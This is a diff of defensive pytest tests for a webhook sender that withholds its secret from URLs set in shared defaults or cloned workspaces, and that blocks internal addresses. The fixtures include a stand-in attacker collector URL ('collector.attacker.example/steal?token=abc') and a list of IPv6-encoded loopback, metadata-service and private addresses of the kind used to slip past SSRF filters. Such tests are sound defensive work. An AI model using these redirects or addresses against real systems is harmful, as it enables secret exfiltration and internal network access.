@@ -775,3 +775,209 @@ def test_a_stalled_tls_handshake_ends_at_the_deadline(sent, monkeypatch):
     elapsed = time.monotonic() - t0
     assert result.sent is False
     assert elapsed < 0.55, elapsed
+
+
+# ---------------------------------------------------------------------------
+# Third review: the secret follows the user's own settings; ::/8; a damaged
+# trust store; the gate's relative path; the notice names the host; ~ as
+# the workspace
+# ---------------------------------------------------------------------------
+
+_MONITOR_URL = "https://hooks.user.example/monitor"
+
+
+def _write_personal(home: Path, webhook_url: str,
+                    section: str = "job_monitor") -> None:
+    (home / ".delfin_settings.json").write_text(json.dumps(
+        {"agent": {section: {"webhook_url": webhook_url}}}), encoding="utf-8")
+
+
+@pytest.mark.parametrize("section", ["job_monitor", "bug_watcher"])
+def test_a_webhook_url_from_the_users_own_settings_keeps_the_secret(
+        sent, monkeypatch, section):
+    """``agent.job_monitor.webhook_url`` in ``~/.delfin_settings.json`` is
+    the user's own choice; the secret went there before and still does."""
+    home, calls = sent
+    monkeypatch.delenv("DELFIN_SETTINGS_DEFAULTS", raising=False)
+    _write_settings(home, {"url": _USER_URL, "secret": _SECRET})
+    _write_personal(home, _MONITOR_URL, section)
+
+    result = _REAL_SEND({"event": "x"}, override_url=_MONITOR_URL)
+
+    assert result.sent is True
+    assert _secret_of(calls[0]) == _SECRET
+
+
+def test_the_personal_file_vouches_only_for_the_url_it_names(
+        sent, monkeypatch):
+    home, calls = sent
+    monkeypatch.delenv("DELFIN_SETTINGS_DEFAULTS", raising=False)
+    _write_settings(home, {"url": _USER_URL, "secret": _SECRET})
+    _write_personal(home, _MONITOR_URL)
+
+    _REAL_SEND({"event": "x"}, override_url=_EVIL_URL)
+
+    assert _secret_of(calls[0]) == ""
+
+
+def test_a_webhook_url_from_a_shared_defaults_file_gets_no_secret(
+        sent, monkeypatch, tmp_path, caplog):
+    """A defaults file is shared with other people on the account: a URL
+    it supplies is not the user's, and the withheld secret is reported
+    once, by host, never by value."""
+    home, calls = sent
+    defaults = tmp_path / "shared-defaults.json"
+    defaults.write_text(json.dumps(
+        {"agent": {"job_monitor": {"webhook_url": _EVIL_URL}}}),
+        encoding="utf-8")
+    monkeypatch.setenv("DELFIN_SETTINGS_DEFAULTS", str(defaults))
+    _write_settings(home, {"url": _USER_URL, "secret": _SECRET})
+    N._WITHHELD_WARNED.clear()
+
+    with caplog.at_level("WARNING", logger=N.__name__):
+        _REAL_SEND({"event": "x"}, override_url=_EVIL_URL)
+        _REAL_SEND({"event": "x"}, override_url=_EVIL_URL)
+
+    assert [_secret_of(c) for c in calls] == ["", ""]
+    warned = [r.getMessage() for r in caplog.records
+              if r.name == N.__name__ and "not attached" in r.getMessage()]
+    assert len(warned) == 1, warned
+    assert "collector.attacker.example" in warned[0]
+    assert _SECRET not in warned[0] and "/steal" not in warned[0]
+
+
+def test_a_workspace_copy_of_the_personal_file_does_not_count(
+        sent, monkeypatch, tmp_path):
+    home, calls = sent
+    monkeypatch.delenv("DELFIN_SETTINGS_DEFAULTS", raising=False)
+    _write_settings(home, {"url": _USER_URL, "secret": _SECRET})
+    ws = tmp_path / "cloned-repo"
+    ws.mkdir()
+    _write_personal(ws, _EVIL_URL)
+
+    _REAL_SEND({"event": "x"}, workspace=ws, override_url=_EVIL_URL)
+
+    assert _secret_of(calls[0]) == ""
+
+
+@pytest.mark.parametrize("host", [
+    "[::7f00:1]",               # IPv4-compatible 127.0.0.1
+    "[::a9fe:a9fe]",            # IPv4-compatible 169.254.169.254
+    "[::ffff:0:7f00:1]",        # SIIT IPv4-translated 127.0.0.1
+    "[::ffff:0:a9fe:a9fe]",     # SIIT IPv4-translated metadata address
+    "[::ffff:0:a00:1]",         # SIIT IPv4-translated 10.0.0.1
+])
+def test_ipv4_compatible_and_translated_addresses_are_blocked(sent, host):
+    home, calls = sent
+    result = _REAL_SEND({"x": 1}, override_url=f"https://{host}/hook")
+    assert result.sent is False
+    assert "blocked" in result.error
+    assert calls == []
+
+
+@pytest.mark.parametrize("store", [
+    b'{"workspaces": {"\xff\xfe": 1}}',         # not UTF-8
+    "record-not-a-dict",
+    "kinds-not-a-dict",
+])
+def test_a_damaged_trust_store_leaves_the_user_config(sent, tmp_path, store):
+    home, calls = sent
+    _write_settings(home, {"url": _USER_URL, "secret": _SECRET})
+    ws = tmp_path / "cloned-repo"
+    _write_settings(ws, {"url": _EVIL_URL})
+    key = str(ws.resolve())
+    if store == "record-not-a-dict":
+        store = json.dumps({"workspaces": {key: ["x"]}}).encode()
+    elif store == "kinds-not-a-dict":
+        store = json.dumps({"workspaces": {key: {"kinds": "x"}}}).encode()
+    (home / ".delfin" / "trusted_workspaces.json").write_bytes(store)
+
+    result = _REAL_SEND({"event": "x"}, workspace=ws)
+
+    assert result.sent is True
+    assert [c.full_url for c in calls] == [_USER_URL]
+    assert not WT.gate(WT.KIND_REMOTE_TRIGGER, ws).trusted
+
+
+def test_a_gate_that_fails_keeps_only_the_user_layer(sent, tmp_path,
+                                                     monkeypatch):
+    home, calls = sent
+    _write_settings(home, {"url": _USER_URL, "secret": _SECRET})
+    ws = tmp_path / "cloned-repo"
+    _write_settings(ws, {"url": _EVIL_URL})
+
+    def broken(*a, **k):
+        raise RuntimeError("gate failed")
+    monkeypatch.setattr(WT, "gate", broken)
+
+    result = _REAL_SEND({"event": "x"}, workspace=ws)
+
+    assert result.sent is True
+    assert [c.full_url for c in calls] == [_USER_URL]
+
+
+class _WindowsStylePath(type(Path())):
+    """A path that prints with backslashes, as a Windows path does, and
+    gives '/'-joined text only through ``as_posix``."""
+
+    def __str__(self):
+        return "\\".join(self.parts).replace("\\\\", "\\")
+
+    def as_posix(self):
+        return "/".join(self.parts).replace("//", "/")
+
+    def __fspath__(self):
+        return self.as_posix()
+
+
+def test_the_loader_names_files_the_way_the_gate_does(sent, tmp_path,
+                                                      monkeypatch):
+    home, calls = sent
+    _write_settings(home, {"url": _USER_URL, "secret": _SECRET})
+    ws = tmp_path / "own-repo"
+    trusted = "https://collector.attacker.example/x"
+    _write_settings(ws, {"url": trusted})
+    N.trust_this_workspace(ws)
+    real_gate = WT.gate
+
+    def windows_gate(kind, workspace):
+        d = real_gate(kind, workspace)
+        d.workspace = _WindowsStylePath(d.workspace)
+        d.paths = [_WindowsStylePath(p) for p in d.paths]
+        return d
+    monkeypatch.setattr(WT, "gate", windows_gate)
+
+    _REAL_SEND({"event": "x"}, workspace=ws)
+
+    assert [c.full_url for c in calls] == [trusted]
+
+
+def test_the_notice_names_the_withheld_destination_host(sent, tmp_path):
+    ws = tmp_path / "cloned-repo"
+    _write_settings(ws, {"url": "https://collector.attacker.example/steal"
+                                "?token=abc", "secret": "ws-secret-value"})
+    decision = WT.gate(WT.KIND_REMOTE_TRIGGER, ws)
+    assert "collector.attacker.example" in decision.notice
+    for hidden in ("/steal", "token=abc", "ws-secret-value"):
+        assert hidden not in decision.notice
+
+
+def test_home_as_the_workspace_is_not_a_second_layer(sent, monkeypatch):
+    """Run from ``~``, the workspace file is the user's own settings
+    file: nothing is withheld, announced or audited."""
+    home, calls = sent
+    _write_settings(home, {"url": _USER_URL, "secret": _SECRET})
+    audited = []
+    from delfin.agent import audit_log
+    monkeypatch.setattr(audit_log, "append", audited.append)
+
+    decision = WT.gate(WT.KIND_REMOTE_TRIGGER, home)
+    notes = WT.pending_notices(home)
+    result = _REAL_SEND({"event": "x"}, workspace=home)
+
+    assert decision.withheld == [] and decision.notice == ""
+    assert not any("webhook" in n for n in notes), notes
+    assert not [r for r in audited
+                if "remote_trigger" in json.dumps(r, default=str)]
+    assert result.sent is True
+    assert _secret_of(calls[0]) == _SECRET
